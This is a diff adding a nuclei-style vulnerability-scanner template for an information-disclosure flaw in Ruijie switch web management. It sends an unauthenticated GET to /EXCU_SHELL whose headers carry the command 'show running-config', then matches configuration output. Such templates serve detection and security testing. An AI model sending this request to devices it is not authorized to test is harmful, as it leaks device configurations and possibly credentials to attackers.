@@ -1,0 +1,42 @@
+id: ruijie-excu-shell
+name: Ruijie Switch Web Management System EXCU_SHELL - Information Disclosure
+author: momika233
+severity: high
+description: Ruijie switch WEB management system is vulnerable to an EXCU_SHELL information disclosure issue, potentially exposing sensitive system information to unauthorized parties.
+tags:
+- ruijie
+- switch
+- disclosure
+- misconfig
+- vuln
+- nuclei
+references:
+- https://github.com/MzzdToT/HAC_Bored_Writing/tree/main/unauthorized/%E9%94%90%E6%8D%B7%E4%BA%A4%E6%8D%A2%E6%9C%BAWEB%E7%AE%A1%E7%90%86%E7%B3%BB%E7%BB%9FEXCU_SHELL
+- https://github.com/ibaiw/2023Hvv/blob/main/%E9%94%90%E6%8D%B7%E4%BA%A4%E6%8D%A2%E6%9C%BA%20WEB%20%E7%AE%A1%E7%90%86%E7%B3%BB%E7%BB%9F%20EXCU_SHELL%20%E4%BF%A1%E6%81%AF%E6%B3%84%E9%9C%B2.md
+info:
+  imported-from: nuclei
+requests:
+- raw:
+  - 'GET /EXCU_SHELL HTTP/1.1
+
+    Host: {{Host}}
+
+    Cmdnum: ''1''
+
+    Command1: show running-config
+
+    Confirm1: n
+
+
+    '
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: word
+    condition: and
+    words:
+    - Building configuration
+    - Current configuration
+  - type: status
+    status:
+    - 200
